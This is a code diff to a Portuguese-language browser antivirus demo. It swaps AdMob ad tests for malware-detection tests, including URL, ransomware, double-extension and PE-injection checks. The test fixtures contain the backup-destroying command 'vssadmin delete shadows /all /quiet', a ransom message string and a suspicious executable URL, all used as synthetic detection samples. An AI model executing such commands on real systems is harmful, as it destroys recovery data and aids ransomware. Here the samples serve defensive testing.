-            { name: "readme.md", hash: "def456", riskLevel: "low", iocs: [] }
+            { name: "dropper.ps1", hash: "abc123", riskLevel: "critical", detectedFamily: "Trojan.Agent", iocs: ["203.0.113.10"] },
+            { name: "readme.md", hash: "def456", riskLevel: "low", detectedFamily: "", iocs: [] }
         ];
         const onlyCritical = filterReports(sample, { risk: "critical", query: "" });
         if (onlyCritical.length !== 1 || onlyCritical[0].name !== "dropper.ps1") {
             throw new Error("Filtro por nível de risco falhou.");
         }
-        const byIoc = filterReports(sample, { risk: "all", query: "203.0.113.10" });
-        if (byIoc.length !== 1) {
-            throw new Error("Busca textual por IOC falhou.");
+        const byFamily = filterReports(sample, { risk: "all", query: "Trojan.Agent" });
+        if (byFamily.length !== 1) {
+            throw new Error("Busca textual por família de vírus falhou.");
         }
     });
 
@@ -2239,7 +1970,8 @@ async function runAutomatedTestSuite() {
         const sample = [{
             name: 'payload,"especial".js',
             kind: "AMOSTRA SINTÉTICA",
-            riskLabel: "ALTO",
+            riskLabel: "AMEAÇA / ALTO",
+            detectedFamily: "Trojan.Agent",
             score: 65,
             size: 1024,
             entropy: 5.42,
@@ -2258,24 +1990,32 @@ async function runAutomatedTestSuite() {
         }
     });
 
-    await assertCase("12. Validação AdMob IDs & Cooldown de Interstitial", () => {
-        const invalid = validateAdMobIds({ appId: "id-invalido" });
-        if (invalid.valid) throw new Error("App ID malformado deveria ser rejeitado.");
+    await assertCase("12. Análise Estática de URL Suspeita (IP Direto & Executável)", async () => {
+        const check = validateURLInput("http://203.0.113.45/payload.exe");
+        if (!check.valid) throw new Error("URL de teste deveria passar na validação.");
+        const res = await analyzeURLStatic(check.url);
+        if (res.score < 50 || !res.detectedFamily) {
+            throw new Error(`Esperado risco elevado em URL maliciosa, obtido score ${res.score}`);
+        }
+    });
 
-        const valid = validateAdMobIds({
-            appId: "ca-app-pub-3940256099942544~3347511713",
-            bannerUnitId: "ca-app-pub-3940256099942544/6300978111"
+    await assertCase("13. Detecção de Vírus Ransomware & Dupla Extensão", async () => {
+        const buf = new TextEncoder().encode("vssadmin delete shadows /all /quiet\nYOUR FILES ARE ENCRYPTED").buffer;
+        const res = await analyzeFileBuffer({ name: "boleto.pdf.exe", size: buf.byteLength, buffer: buf, isSynthetic: true }, {
+            urls: true, entropy: true, extension: true, ioc: true, binary: true
         });
-        if (!valid.valid || !valid.productionReady) {
-            throw new Error("IDs AdMob válidos deveriam ser aceitos.");
+        if (res.riskLevel !== "critical" || !res.detectedFamily) {
+            throw new Error(`Esperado crítico com família identificada, obtido score ${res.score}`);
         }
+    });
 
-        const now = 1_000_000;
-        if (canTriggerInterstitial(now, now - 10_000, false)) {
-            throw new Error("Cooldown de 90s deveria bloquear disparo automático recente.");
-        }
-        if (!canTriggerInterstitial(now, now - 95_000, false)) {
-            throw new Error("Interstitial deveria ser liberado após 90s.");
+    await assertCase("14. Inspeção Binária de Executável PE (APIs de Injeção)", async () => {
+        const buf = SYNTHETIC_SAMPLES.trojan_pe.buildBuffer();
+        const res = await analyzeFileBuffer({ name: "injetor.exe", size: buf.byteLength, buffer: buf, isSynthetic: true }, {
+            urls: true, entropy: true, extension: true, ioc: true, binary: true
+        });
+        if (res.score < 50 || !res.magic.includes("MZ/PE")) {
+            throw new Error(`Falha na detecção de binário MZ/PE suspeito (score ${res.score}).`);
         }
     });
 
@@ -2298,11 +2038,11 @@ async function runAutomatedTestSuite() {
         </div>
     `).join("");
 
-    addLog(`Suíte QA (12 testes) executada: ${passed}/${cases.length} aprovados em ${elapsed} ms.`);
+    addLog(`Suíte QA (14 testes) executada: ${passed}/${cases.length} aprovados em ${elapsed} ms.`);
 }
 
 /* =========================================================
-   10. EVENT LISTENERS & INICIALIZAÇÃO
+   9. EVENT LISTENERS & INICIALIZAÇÃO
 ========================================================= */
 function switchTab(tabId) {
     document.querySelectorAll(".tab-btn").forEach(b => b.classList.toggle("active", b.dataset.tab === tabId));
@@ -2341,7 +2081,7 @@ dropzone.addEventListener("drop", e => {
 
 $("scanBtn").addEventListener("click", processQueue);
 
-$("scanUrlBtn").addEventListener("click", async () => {
+async function handleUrlScan() {
     const msgEl = $("urlValidationMsg");
     msgEl.textContent = "";
     const check = validateURLInput($("urlInput").value);
@@ -2357,7 +2097,15 @@ $("scanUrlBtn").addEventListener("click", async () => {
     updateMetricsUI();
     renderResults();
     $("urlInput").value = "";
-    addLog(`URL analisada estaticamente: ${report.name} [${report.riskLabel}]`);
+    addLog(`URL analisada estaticamente: ${report.name} [${report.riskLabel}]`, report.score >= 50 ? "err" : "info");
+}
+
+$("scanUrlBtn").addEventListener("click", handleUrlScan);
+$("urlInput").addEventListener("keydown", e => {
+    if (e.key === "Enter") {
+        e.preventDefault();
+        handleUrlScan();
+    }
 });
 
 $("testBtn").addEventListener("click", () => $("testModal").classList.add("show"));
@@ -2405,13 +2153,11 @@ $("runTestsBtn").addEventListener("click", runAutomatedTestSuite);
 
 // Boot
 loadState();
-loadMonetizationConfig();
 updateQueueUI();
 updateMetricsUI();
 renderResults();
 renderFirewallSim();
-renderMonetizationUI();
-addLog("NeonAV Secure PRO ULTRA 2.0 inicializado com 12 testes QA e AdMob Ready.");
+addLog("NeonAV Secure PRO ULTRA 2.0 (Motor Anti-Malware + 14 Testes QA, sem anúncios) inicializado.");
 </script>
 </body>
 </html>
